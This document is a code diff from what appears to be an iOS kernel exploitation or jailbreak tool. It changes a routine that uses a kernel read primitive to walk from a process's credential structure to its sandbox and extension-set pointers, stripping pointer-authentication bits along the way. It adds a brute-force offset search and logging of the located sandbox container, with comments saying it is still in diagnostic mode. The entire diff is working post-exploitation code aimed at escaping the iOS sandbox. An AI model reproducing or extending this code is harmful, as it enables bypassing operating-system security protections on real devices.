@@ -1332,8 +1332,6 @@ static void SBKLog(krw_log_block_t logger, NSString* fmt, ...) {
 static BOOL SBKIsZonePtrRaw(uint64_t raw, uint64_t* accOut) {
     if (!raw) return NO;
     // Tag byte / PAC above bit 38 is stripped by RCDemoPointerForAccess.
-    uint8_t tag = (uint8_t)(raw >> 56);
-    if (tag != 0xff && tag > 0x0f) return NO;
     uint64_t acc = RCDemoPointerForAccess(raw);
     if ((acc & 7) != 0) return NO;
     if (acc < 0xffffffdc00000000ULL || acc > 0xffffffe600000000ULL) return NO;
@@ -1481,7 +1479,8 @@ BOOL krw_duo_patch_sbx_krw(krw_log_block_t logger, NSError** error) {
     if (!SBKReadLocal(ucredAcc, ucredBuf, sizeof(ucredBuf))) return RCFail(error, 303, @"ucred read failed");
 
     uint64_t labelAcc = 0, sbxAcc = 0, esAcc = 0;
-    (void)labelAcc; (void)sbxAcc; (void)esAcc;
+    int crLabelOffUsed = -1, sbxOffUsed = -1, esOffUsed = -1;
+    (void)crLabelOffUsed; (void)sbxOffUsed; (void)esOffUsed;
     size_t ucredReadLen = MIN((size_t)0xB0, (size_t)(0x4000 - (ucredAcc & 0x3fff)));
     uint64_t ucredQ[22] = {0};
     SBKReadLocal(ucredAcc, ucredQ, ucredReadLen & ~7UL);
@@ -1490,7 +1489,7 @@ BOOL krw_duo_patch_sbx_krw(krw_log_block_t logger, NSError** error) {
                (unsigned long long)ucredQ[base], (unsigned long long)ucredQ[base+1], (unsigned long long)ucredQ[base+2], (unsigned long long)ucredQ[base+3]);
     }
 
-    int candLabelOffs[4] = {0x90, 0x0, 0x80, 0x88};
+    int candLabelOffs[4] = {0x78, 0x90, 0x0, 0x80};
     for (int ci = 0; ci < 4; ++ci) {
         int lo = candLabelOffs[ci];
         if ((size_t)lo + 8 > ucredReadLen) continue;
@@ -1542,6 +1541,41 @@ BOOL krw_duo_patch_sbx_krw(krw_log_block_t logger, NSError** error) {
                     }
                 }
             }
+        }
+    }
+    // Also run semantic chain search across candidate offsets using PAC-tolerant pointers.
+    for (int lo = 0x10; lo + 8 <= (int)(ucredReadLen); lo += 8) {
+        uint64_t lRaw = ucredQ[lo / 8], lAcc = 0;
+        if (!SBKIsZonePtrRaw(lRaw, &lAcc)) continue;
+        for (int so = 0; so <= 0x28; so += 8) {
+            uint64_t sRaw = 0;
+            if (!SBKReadLocal(lAcc + so, &sRaw, 8)) continue;
+            uint64_t sAcc = 0;
+            if (!SBKIsZonePtrRaw(sRaw, &sAcc)) continue;
+            for (int eo = 0; eo <= 0x28; eo += 8) {
+                uint64_t eRaw = 0;
+                if (!SBKReadLocal(sAcc + eo, &eRaw, 8)) continue;
+                uint64_t eAcc = 0;
+                if (!SBKIsZonePtrRaw(eRaw, &eAcc)) continue;
+                uint64_t tRawB = 0; int tBi = 0;
+                if (SBKWalkBucketsFindNode(eAcc, NULL, NO, &tRawB, &tBi)) {
+                    labelAcc = lAcc; sbxAcc = sAcc; esAcc = eAcc;
+                    crLabelOffUsed = lo; sbxOffUsed = so; esOffUsed = eo;
+                    break;
+                }
+            }
+            if (esAcc) break;
+        }
+        if (esAcc) break;
+    }
+    if (esAcc) {
+        SBKLog(logger, @"FOUND_CHAIN lo=0x%x so=0x%x eo=0x%x label=0x%llx sbx=0x%llx es=0x%llx",
+               crLabelOffUsed, sbxOffUsed, esOffUsed, (unsigned long long)labelAcc, (unsigned long long)sbxAcc, (unsigned long long)esAcc);
+        uint64_t tRawB = 0; int tBi = -1;
+        uint64_t cnRaw = SBKWalkBucketsFindNode(esAcc, logger, YES, &tRawB, &tBi);
+        if (cnRaw) {
+            SBKLog(logger, @"FOUND_CONTAINER raw=0x%llx bucketIdx=%d bucketRaw=0x%llx", (unsigned long long)cnRaw, tBi, (unsigned long long)tRawB);
+            return YES; // krw_duo_patch_sbx_krw return YES (diagnostic mode: no patch applied yet)
         }
     }
     return RCFail(error, 304, @"diag dump complete");
